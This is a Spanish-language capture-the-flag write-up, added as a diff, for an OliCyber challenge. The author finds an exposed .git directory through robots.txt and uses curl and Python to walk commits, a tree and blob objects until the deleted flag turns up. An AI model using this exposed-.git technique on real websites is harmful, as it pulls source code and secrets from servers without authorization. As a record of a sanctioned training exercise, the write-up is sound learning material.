@@ -1,0 +1,90 @@
+vamos a robots.txt a ver si vemos algo y vemos
+
+User-agent: *
+Disallow: /index.js
+Disallow: /package.json
+Disallow: /.git
+
+
+hacemos esto
+
+http://iforgot.challs.olicyber.it/.git/index
+
+hay mas opciones para probar
+
+/.git/HEAD -> master -> donde esta git ahora mismo
+/.git/config
+/.git/description
+/.git/index -> info de los archivos que forman el estado actual
+
+hacemos index y luego probamos head
+
+se nos descarga un archivo que contiene
+
+refs/heads/master
+asi que vamos ahi
+
+HEAD
+ ↓
+master
+ ↓
+bb2b038954...
+ ↓
+.git/objects/bb/2b038954...
+ ↓
+commit actual
+ ↓
+commit anterior
+ ↓
+¿estaba la flag ahí?
+
+nah id win no estaba ahi chabon <><| |><>
+
+ 
+hagamos esto y veamos que es el archivo
+
+curl -o objeto \
+http://iforgot.challs.olicyber.it/.git/objects/bb/2b038954f222b7ba4221cf125773f8557eadfb
+
+
+es un zlib asi que imprimimos su contenido con python
+
+commit 229\x00tree 51d8e73a3da9180863106a1bb58bfcc0b06784d8
+parent d52d798aca74f1599b7615f31bfb95ec5740d437
+author SuperHacker11 <super@hackerz.real> 1758184889 +0000
+committer SuperHacker11 <super@hackerz.real> 1758184889 +0000
+removed flag
+
+parent es la version anterior
+
+commit actual
+   ↓
+"removed flag"
+   ↓
+parent d52d798...
+   ↓
+versión ANTERIOR
+
+hacemos 
+
+curl -o anterior \
+http://iforgot.challs.olicyber.it/.git/objects/d5/2d798aca74f1599b7615f31bfb95ec5740d437
+
+ahora lo hacemos con el tree
+
+curl -o tree \
+http://iforgot.challs.olicyber.it/.git/objects/5f/8a887f521b9e153d07657fe408c931d36bb6cc
+
+
+b'tree 233\x00100644 .gitignore\x00\xc2e\x8d}\x1b1\x84\x8c;q\x96\x05C\xcb\x03h\xe5l\xd4\xc7100644 flag.txt\x00\x94V\xdepq\n\x02H\x9cD\xf1\x04\xfb+\x00,\xc0\x8b\xf3\x1a100644 index.js\x00\xebg\xb8\xe2\x1e_\xa0\x107\x87\xf2\xc6\x1aH\xc7GSu\xecX100644 package-lock.json\x00\x95\xcc[\xc9:\xe7z\xea\x04\xba\xd5\n\xa2F7\xfb\xa6\x04\x0cW100644 package.json\x00 P\x1e\x91>\x94\xf4\x0e\xd3\xf2y\xf1\x10\x1c\x16B!\x02mD100644 robots.txt\x00\x94\n\xc2+C\xd9X\xac0\xff$|\xb6\x8e\x8f\xd2*l\x9c\xdc'
+
+
+tree lo que contiene es simplemente como el sha que apunta al contenido de los archivos en esa version
+
+por eso lo que queremos es imprimir la direccion de lo que apunta a flag.txt 
+
+que lo hacemos con el otro archivo de python que no es dec
+
+curl -o flag http://iforgot.challs.olicyber.it/.git/objects/94/56de70710a02489c44f104fb2b002cc08bf31a
+
+ahora descomprimimos ese archivo usando python3 dec.py y ahi esta la flag ingresamos el nombre flag y estamos
